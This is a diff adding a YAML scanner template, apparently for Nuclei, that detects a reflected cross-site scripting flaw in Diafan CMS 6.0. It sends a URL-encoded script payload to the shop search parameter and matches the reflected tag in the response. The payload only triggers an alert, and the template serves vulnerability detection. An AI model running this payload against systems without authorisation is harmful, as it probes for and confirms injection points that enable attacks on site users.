@@ -1,0 +1,30 @@
+id: diafan-cms-xss
+info:
+  name: Diafan CMS 6.0 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - diafan
+  - cms
+  - reflected
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/shop/?module=shop&action=search&cat_id=0&a=%22%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E&pr1=0&pr2=0'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"><script>alert(document.domain)</script>'
+    - DIAFAN.CMS
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
